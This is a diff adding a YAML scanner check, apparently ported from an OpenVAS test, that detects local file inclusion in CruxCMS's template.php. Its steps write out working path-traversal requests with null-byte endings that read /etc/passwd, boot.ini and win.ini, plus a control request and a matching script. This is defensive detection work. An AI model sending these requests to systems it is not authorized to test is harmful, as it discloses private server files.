@@ -1,0 +1,121 @@
+# CruxCMS — local file inclusion in includes/template.php (style parameter)
+#
+# includes/template.php includes the file named by the style parameter; a path made of ../ sequences and
+# ended by a null byte reads any file the web server can open.
+#
+# Detection (QoD 75, read-only): under /cruxcms and the web root, GET
+# <dir>/includes/template.php?style=<15 x ../>etc/passwd%00 must return a passwd line (root:...:0:0), or the
+# same request for boot.ini / windows/win.ini must return its content, while the request for a random
+# non-existent file name returns neither.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_cruxcms_45594.nasl (GPL-2.0-only).
+# The other flaws listed for this product (security bypass, upload, SQL injection, XSS, disclosure) are not
+# covered: the source only sends the traversal request. Improvement over the NASL: a control request for a
+# random missing file filters out servers that return the same text for any request.
+#
+# Requests go through tcp_connect so the ../ sequences and the %00 reach the server byte for byte.
+uid: 1e60b92e-b2d0-4313-b3db-68e9d84bcf58
+name: "CruxCMS includes/template.php style local file inclusion"
+description: |
+  The includes/template.php script of CruxCMS includes the file named by its style parameter without
+  restricting the path, so a request made of ../ sequences and a trailing null byte returns arbitrary local
+  files.
+
+  This check requests template.php under /cruxcms and the web root with a traversal to /etc/passwd, and to
+  boot.ini and windows/win.ini, and reports the issue when the reply holds a passwd line or the content of one of
+  the Windows files while a request for a random non-existent file holds none of them. Nothing is written to
+  the target.
+cves: []
+cvss: 7.5
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [cruxcms, lfi, path-traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2011/gb_cruxcms_45594.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/45594"
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+
+  - id: init-passwd
+    action: set_var
+    var_name: passwd
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["/cruxcms", ""]
+
+  - id: init-boot
+    action: set_var
+    var_name: boot
+    var_value: {connected: false, banner: ""}
+
+  - id: init-win
+    action: set_var
+    var_name: win
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/includes/template.php?style=../../../../../../../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: passwd
+
+  - id: read-boot
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/includes/template.php?style=../../../../../../../../../../../../../../../boot.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: boot
+
+  - id: read-win
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/includes/template.php?style=../../../../../../../../../../../../../../../windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: win
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/includes/template.php?style=../../../../../../../../../../../../../../../etc/{{sc.ctl}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let txt = |r| if r.connected && type_of(r.banner) == "string" { r.banner } else { "" };
+      let hit = |b| ereg("root:.*:0:0", b) || ereg("\\[boot loader\\]", b) || ereg("for 16-bit app support", b);
+      let any = hit.call(txt.call(passwd)) || hit.call(txt.call(boot)) || hit.call(txt.call(win));
+      #{ ok: ctl.connected && any && !hit.call(txt.call(ctl)) }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "CruxCMS template.php style local file inclusion"
+        description: "A request to includes/template.php with ../ sequences and a trailing null byte in the style parameter returned the content of a system file, while a request for a random non-existent file returned nothing of the kind: any file readable by the web server can be disclosed."
+        remediation: "Upgrade CruxCMS to a release that validates the style parameter, or replace the application, and do not expose it to untrusted users."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/includes/template.php?style=../../../etc/passwd%00 returned system file content; a random non-existent file did not"
+      stop: true
